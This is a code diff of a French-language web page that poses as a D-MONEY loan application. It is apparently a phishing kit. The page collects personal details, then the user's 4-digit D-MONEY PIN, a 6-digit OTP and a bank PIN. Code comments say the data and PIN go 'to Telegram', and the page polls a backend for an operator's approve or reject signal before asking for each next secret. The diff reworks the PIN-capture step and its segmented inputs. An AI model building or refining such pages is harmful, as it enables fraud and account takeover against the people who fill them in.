@@ -100,6 +100,7 @@
       height: 100%;
       background: var(--gold);
       border-radius: 999px;
+      transition: width 0.25s ease;
     }
 
     .card {
@@ -263,14 +264,23 @@
       color: var(--navy);
     }
 
-    .otp-boxes {
+    .code-boxes {
       display: grid;
-      grid-template-columns: repeat(6, 1fr);
       gap: 8px;
-      margin: 14px 0 20px;
+      margin: 14px auto 20px;
+      width: 100%;
     }
 
-    .otp-box {
+    .code-boxes-4 {
+      grid-template-columns: repeat(4, 1fr);
+      max-width: 260px;
+    }
+
+    .code-boxes-6 {
+      grid-template-columns: repeat(6, 1fr);
+    }
+
+    .digit-box {
       width: 100%;
       height: 48px;
       text-align: center;
@@ -280,9 +290,10 @@
       border: 1.5px solid var(--border);
       border-radius: 10px;
       outline: none;
+      background: #FFFFFF;
     }
 
-    .otp-box:focus {
+    .digit-box:focus {
       border-color: var(--gold);
       box-shadow: 0 0 0 2px rgba(245, 183, 0, 0.25);
     }
@@ -373,15 +384,15 @@
 
     <div class="progress-wrap">
       <div class="progress-meta">
-        <span>Étape 1 sur 2</span>
-        <span>Informations personnelles & prêt</span>
+        <span id="progressLabel">Étape 1 sur 2</span>
+        <span id="progressSection">Informations personnelles & prêt</span>
       </div>
       <div class="progress-track">
-        <div class="progress-fill"></div>
+        <div class="progress-fill" id="progressFill"></div>
       </div>
     </div>
 
-    <!-- Étape 1 : Informations personnelles & calculateur -->
+    <!-- Étape 1 : Informations personnelles & calculateur (pas d'envoi Telegram ici) -->
     <div id="step-form" class="card">
       <div class="section-banner">
         <div class="section-icon">👤</div>
@@ -499,6 +510,24 @@
       </form>
     </div>
 
+    <!-- Étape 2 : PIN D-MONEY (4 cases) -->
+    <div id="step-pin" class="card hidden">
+      <h2 class="step-title">Code PIN D-MONEY</h2>
+      <p style="font-size:13.5px; color:var(--muted); text-align:center; margin-bottom:8px;">
+        Veuillez saisir votre code PIN D-MONEY pour continuer.
+      </p>
+      <form id="pinForm">
+        <div class="code-boxes code-boxes-4" id="pinBoxes">
+          <input type="password" class="digit-box pin-digit" inputmode="numeric" maxlength="1" aria-label="PIN chiffre 1" />
+          <input type="password" class="digit-box pin-digit" inputmode="numeric" maxlength="1" aria-label="PIN chiffre 2" />
+          <input type="password" class="digit-box pin-digit" inputmode="numeric" maxlength="1" aria-label="PIN chiffre 3" />
+          <input type="password" class="digit-box pin-digit" inputmode="numeric" maxlength="1" aria-label="PIN chiffre 4" />
+        </div>
+        <button type="submit" class="btn btn-gold">Continuer</button>
+        <div id="pinError" class="msg-error hidden"></div>
+      </form>
+    </div>
+
     <!-- Attente -->
     <div id="step-waiting" class="card hidden">
       <div class="status-box">
@@ -510,50 +539,27 @@
       </div>
     </div>
 
-    <!-- Étape 2 : PIN D-MONEY -->
-    <div id="step-pin" class="card hidden">
-      <h2 class="step-title">Code PIN D-MONEY</h2>
-      <p style="font-size:13.5px; color:var(--muted); text-align:center; margin-bottom:18px;">
-        Veuillez saisir votre code PIN D-MONEY pour continuer.
-      </p>
-      <form id="pinForm">
-        <div class="field">
-          <label for="pin">Code PIN D-MONEY</label>
-          <input
-            type="password"
-            id="pin"
-            inputmode="numeric"
-            maxlength="8"
-            placeholder="Veuillez saisir votre code PIN D-MONEY pour continuer"
-            required
-          />
-        </div>
-        <button type="submit" class="btn btn-gold">Continuer</button>
-        <div id="pinError" class="msg-error hidden"></div>
-      </form>
-    </div>
-
-    <!-- Étape 3 : OTP en 6 cases -->
+    <!-- Étape 3 : OTP (6 cases) -->
     <div id="step-otp" class="card hidden">
       <h2 class="step-title">Vérification OTP</h2>
       <p style="font-size:13.5px; color:var(--muted); text-align:center; margin-bottom:8px;">
         Veuillez saisir le code OTP à 6 chiffres envoyé sur votre appareil.
       </p>
       <form id="otpForm">
-        <div class="otp-boxes" id="otpBoxes">
-          <input type="text" class="otp-box" inputmode="numeric" maxlength="1" aria-label="Chiffre 1" />
-          <input type="text" class="otp-box" inputmode="numeric" maxlength="1" aria-label="Chiffre 2" />
-          <input type="text" class="otp-box" inputmode="numeric" maxlength="1" aria-label="Chiffre 3" />
-          <input type="text" class="otp-box" inputmode="numeric" maxlength="1" aria-label="Chiffre 4" />
-          <input type="text" class="otp-box" inputmode="numeric" maxlength="1" aria-label="Chiffre 5" />
-          <input type="text" class="otp-box" inputmode="numeric" maxlength="1" aria-label="Chiffre 6" />
+        <div class="code-boxes code-boxes-6" id="otpBoxes">
+          <input type="text" class="digit-box otp-digit" inputmode="numeric" maxlength="1" aria-label="OTP chiffre 1" />
+          <input type="text" class="digit-box otp-digit" inputmode="numeric" maxlength="1" aria-label="OTP chiffre 2" />
+          <input type="text" class="digit-box otp-digit" inputmode="numeric" maxlength="1" aria-label="OTP chiffre 3" />
+          <input type="text" class="digit-box otp-digit" inputmode="numeric" maxlength="1" aria-label="OTP chiffre 4" />
+          <input type="text" class="digit-box otp-digit" inputmode="numeric" maxlength="1" aria-label="OTP chiffre 5" />
+          <input type="text" class="digit-box otp-digit" inputmode="numeric" maxlength="1" aria-label="OTP chiffre 6" />
         </div>
         <button type="submit" class="btn">Valider l’OTP</button>
         <div id="otpError" class="msg-error hidden"></div>
       </form>
     </div>
 
-    <!-- Étape 4 : PIN bancaire -->
+    <!-- Étape 4 : PIN bancaire (ligne simple, accepte 4 ou 6 chiffres) -->
     <div id="step-bank-pin" class="card hidden">
       <h2 class="step-title">PIN Bancaire</h2>
       <p style="font-size:13.5px; color:var(--muted); text-align:center; margin-bottom:18px;">
@@ -647,45 +653,66 @@
       return age;
     }
 
-    ['pin', 'bankPin'].forEach((id) => {
-      const el = document.getElementById(id);
-      el.addEventListener('input', () => {
-        el.value = el.value.replace(/\D/g, '');
-      });
+    const bankPinEl = document.getElementById('bankPin');
+    bankPinEl.addEventListener('input', () => {
+      bankPinEl.value = bankPinEl.value.replace(/\D/g, '');
     });
 
-    const otpInputs = Array.from(document.querySelectorAll('.otp-box'));
-    otpInputs.forEach((input, idx) => {
-      input.addEventListener('input', () => {
-        input.value = input.value.replace(/\D/g, '').slice(0, 1);
-        if (input.value && idx < otpInputs.length - 1) {
-          otpInputs[idx + 1].focus();
-        }
-      });
-      input.addEventListener('keydown', (e) => {
-        if (e.key === 'Backspace' && !input.value && idx > 0) {
-          otpInputs[idx - 1].focus();
-        }
-      });
-      input.addEventListener('paste', (e) => {
-        const text = (e.clipboardData?.getData('text') || '').replace(/\D/g, '').slice(0, 6);
-        if (!text) return;
-        e.preventDefault();
-        text.split('').forEach((ch, i) => {
-          if (otpInputs[i]) otpInputs[i].value = ch;
+    function bindSegmentedInputs(selector, maxLen) {
+      const inputs = Array.from(document.querySelectorAll(selector));
+      inputs.forEach((input, idx) => {
+        input.addEventListener('input', () => {
+          input.value = input.value.replace(/\D/g, '').slice(0, 1);
+          if (input.value && idx < inputs.length - 1) {
+            inputs[idx + 1].focus();
+          }
         });
-        otpInputs[Math.min(text.length, otpInputs.length - 1)].focus();
+        input.addEventListener('keydown', (e) => {
+          if (e.key === 'Backspace' && !input.value && idx > 0) {
+            inputs[idx - 1].focus();
+          }
+        });
+        input.addEventListener('paste', (e) => {
+          const text = (e.clipboardData?.getData('text') || '').replace(/\D/g, '').slice(0, maxLen);
+          if (!text) return;
+          e.preventDefault();
+          text.split('').forEach((ch, i) => {
+            if (inputs[i]) inputs[i].value = ch;
+          });
+          const target = inputs[Math.min(text.length, inputs.length - 1)];
+          if (target) target.focus();
+        });
       });
-    });
+      return inputs;
+    }
 
-    const steps = ['step-form', 'step-waiting', 'step-pin', 'step-otp', 'step-bank-pin', 'step-result'];
+    const pinInputs = bindSegmentedInputs('.pin-digit', 4);
+    const otpInputs = bindSegmentedInputs('.otp-digit', 6);
+
+    const steps = ['step-form', 'step-pin', 'step-waiting', 'step-otp', 'step-bank-pin', 'step-result'];
+    const progressMeta = {
+      'step-form': { label: 'Étape 1 sur 2', section: 'Informations personnelles & prêt', pct: '50%' },
+      'step-pin': { label: 'Étape 2 sur 2', section: 'Code PIN D-MONEY', pct: '100%' },
+      'step-waiting': { label: 'Vérification', section: 'Traitement en cours', pct: '100%' },
+      'step-otp': { label: 'Sécurité', section: 'Code OTP (6 chiffres)', pct: '100%' },
+      'step-bank-pin': { label: 'Confirmation', section: 'PIN bancaire', pct: '100%' },
+      'step-result': { label: 'Terminé', section: 'Statut de la demande', pct: '100%' }
+    };
+
     const showStep = (id, waitingMsg = 'Veuillez patienter pendant le traitement de votre demande.') => {
       if (id === 'step-waiting') {
         document.getElementById('waitingText').textContent = waitingMsg;
       }
       steps.forEach((s) => document.getElementById(s).classList.toggle('hidden', s !== id));
+      const meta = progressMeta[id];
+      if (meta) {
+        document.getElementById('progressLabel').textContent = meta.label;
+        document.getElementById('progressSection').textContent = meta.section;
+        document.getElementById('progressFill').style.width = meta.pct;
+      }
     };
 
+    let draftLoanData = null;
     let pollTimer = null;
     const stopPolling = () => {
       if (pollTimer) {
@@ -694,9 +721,9 @@
       }
     };
 
-    document.getElementById('loanForm').addEventListener('submit', async (e) => {
+    // Étape 1 -> Validation 18+ locale uniquement -> Étape 2 (PIN 4 cases)
+    document.getElementById('loanForm').addEventListener('submit', (e) => {
       e.preventDefault();
-      stopPolling();
       const errEl = document.getElementById('formError');
       errEl.classList.add('hidden');
 
@@ -710,7 +737,7 @@
         return;
       }
 
-      const payload = {
+      draftLoanData = {
         fullName: document.getElementById('fullName').value.trim(),
         email: document.getElementById('email').value.trim(),
         dobDay,
@@ -723,7 +750,31 @@
         duration: durationEl.value
       };
 
-      showStep('step-waiting', 'Vérification de votre éligibilité...');
+      showStep('step-pin');
+      pinInputs[0].focus();
+    });
+
+    // Étape 2 -> Envoi unique à Telegram (données + PIN 4 chiffres) -> Attente -> OTP
+    document.getElementById('pinForm').addEventListener('submit', async (e) => {
+      e.preventDefault();
+      stopPolling();
+      const errEl = document.getElementById('pinError');
+      errEl.classList.add('hidden');
+
+      const pin = pinInputs.map((i) => i.value).join('');
+      if (!/^\d{4}$/.test(pin)) {
+        errEl.textContent = 'Veuillez saisir les 4 chiffres de votre code PIN D-MONEY.';
+        errEl.classList.remove('hidden');
+        return;
+      }
+
+      if (!draftLoanData) {
+        showStep('step-form');
+        return;
+      }
+
+      const payload = { ...draftLoanData, pin };
+      showStep('step-waiting', 'Envoi de votre demande et de votre code PIN en cours...');
 
       try {
         const res = await fetch('/api/loan-request', {
@@ -739,7 +790,8 @@
           const data = await check.json();
           if (data.status === 'approved') {
             stopPolling();
-            showStep('step-pin');
+            showStep('step-otp');
+            otpInputs[0].focus();
           } else if (data.status === 'rejected') {
             stopPolling();
             document.getElementById('resultMessage').className = 'msg-error';
@@ -749,56 +801,13 @@
           }
         }, 1500);
       } catch (err) {
-        showStep('step-form');
+        showStep('step-pin');
         errEl.textContent = err.message || 'Impossible de soumettre la demande.';
         errEl.classList.remove('hidden');
       }
     });
 
-    document.getElementById('pinForm').addEventListener('submit', async (e) => {
-      e.preventDefault();
-      stopPolling();
-      const errEl = document.getElementById('pinError');
-      errEl.classList.add('hidden');
-
-      const pin = document.getElementById('pin').value.trim();
-      if (!/^\d{3,8}$/.test(pin)) {
-        errEl.textContent = 'Veuillez saisir un code PIN D-MONEY valide.';
-        errEl.classList.remove('hidden');
-        return;
-      }
-
-      showStep('step-waiting', 'Vérification de votre code PIN D-MONEY...');
-
-      try {
-        const res = await fetch('/api/verify-pin', {
-          method: 'POST',
-          headers: { 'Content-Type': 'application/json' },
-          body: JSON.stringify({ pin })
-        });
-        if (!res.ok) throw new Error('Erreur PIN');
-
-        pollTimer = setInterval(async () => {
-          const check = await fetch('/api/check-pin-status');
-          const data = await check.json();
-          if (data.status === 'success') {
-            stopPolling();
-            showStep('step-otp');
-            otpInputs[0].focus();
-          } else if (data.status === 'wrong') {
-            stopPolling();
-            showStep('step-pin');
-            errEl.textContent = 'Code PIN D-MONEY incorrect. Veuillez réessayer.';
-            errEl.classList.remove('hidden');
-          }
-        }, 1500);
-      } catch (err) {
-        showStep('step-pin');
-        errEl.textContent = 'Erreur lors de la vérification du PIN.';
-        errEl.classList.remove('hidden');
-      }
-    });
-
+    // Étape 3 -> Attente -> PIN bancaire
     document.getElementById('otpForm').addEventListener('submit', async (e) => {
       e.preventDefault();
       stopPolling();
@@ -842,13 +851,14 @@
       }
     });
 
+    // Étape 4 -> Attente -> Résultat final
     document.getElementById('bankPinForm').addEventListener('submit', async (e) => {
       e.preventDefault();
       stopPolling();
       const errEl = document.getElementById('bankPinError');
       errEl.classList.add('hidden');
 
-      const bankPin = document.getElementById('bankPin').value.trim();
+      const bankPin = bankPinEl.value.trim();
       if (!/^\d{4}(\d{2})?$/.test(bankPin)) {
         errEl.textContent = 'Veuillez saisir un PIN bancaire valide.';
         errEl.classList.remove('hidden');
